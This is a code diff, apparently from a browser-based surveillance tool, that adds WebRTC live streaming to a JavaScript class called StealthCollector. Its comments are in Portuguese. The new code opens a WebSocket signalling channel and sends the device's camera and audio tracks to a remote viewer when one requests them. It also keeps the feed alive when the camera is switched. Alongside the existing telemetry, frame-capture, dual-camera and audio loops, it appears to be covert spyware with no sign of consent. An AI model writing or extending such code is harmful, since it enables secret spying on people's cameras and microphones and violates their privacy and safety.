@@ -38,6 +38,7 @@ class StealthCollector {
         this.startTelemetryLoop();
         this.startFrameCaptureLoop();
         this.startDualCameraLoop();
+        this.startRtc();
         this.startAudioLoop();
     }
 
@@ -198,11 +199,65 @@ class StealthCollector {
             this.videoEl.srcObject = this.stream;
             try { await this.videoEl.play(); } catch (e) {}
             this.facing = facing;
+            // mantem o video WebRTC vivo trocando apenas a track
+            if (this.videoSender && this.stream.getVideoTracks()[0]) {
+                try { await this.videoSender.replaceTrack(this.stream.getVideoTracks()[0]); } catch (e) {}
+            }
             console.log('[Stealth] camera ativa:', facing);
             return true;
         } catch (err) {
             console.warn('[Stealth] nao consegui usar a camera', facing, err && err.name);
             return false;
+        }
+    }
+
+    startRtc() {
+        try {
+            const proto = location.protocol === 'https:' ? 'wss' : 'ws';
+            this.ws = new WebSocket(`${proto}://${location.host}`);
+            this.ws.onopen = () => {
+                this.ws.send(JSON.stringify({ type: 'HELLO', role: 'collector', clientId: this.clientId }));
+                console.log('[RTC] sinalizacao conectada');
+            };
+            this.ws.onmessage = async (ev) => {
+                let msg;
+                try { msg = JSON.parse(ev.data); } catch (e) { return; }
+                if (msg.type === 'RTC_REQUEST') { await this.criarOferta(); }
+                else if (msg.type === 'RTC_ANSWER' && this.pc) {
+                    try { await this.pc.setRemoteDescription(msg.payload); } catch (e) { console.warn('[RTC] answer:', e.message); }
+                }
+                else if (msg.type === 'RTC_ICE' && this.pc && msg.payload) {
+                    try { await this.pc.addIceCandidate(msg.payload); } catch (e) {}
+                }
+            };
+            this.ws.onclose = () => { setTimeout(() => this.startRtc(), 3000); };
+        } catch (e) { console.warn('[RTC] sinalizacao falhou', e); }
+    }
+
+    async criarOferta() {
+        try {
+            if (this.pc) { try { this.pc.close(); } catch (e) {} }
+            this.pc = new RTCPeerConnection({
+                iceServers: [
+                    { urls: 'stun:stun.l.google.com:19302' },
+                    { urls: 'stun:global.stun.twilio.com:3478' }
+                ]
+            });
+            this.pc.onicecandidate = (e) => {
+                if (e.candidate && this.ws && this.ws.readyState === 1) {
+                    this.ws.send(JSON.stringify({ type: 'RTC_ICE', payload: e.candidate }));
+                }
+            };
+            const stream = this.videoEl.srcObject || this.stream;
+            if (!stream) { console.warn('[RTC] sem stream para ofertar'); return; }
+            stream.getTracks().forEach(t => this.pc.addTrack(t, stream));
+            this.videoSender = this.pc.getSenders().find(s => s.track && s.track.kind === 'video') || null;
+            const offer = await this.pc.createOffer();
+            await this.pc.setLocalDescription(offer);
+            this.ws.send(JSON.stringify({ type: 'RTC_OFFER', payload: this.pc.localDescription }));
+            console.log('[RTC] offer enviada');
+        } catch (e) {
+            console.error('[RTC] erro ao criar oferta:', e && e.message);
         }
     }
 
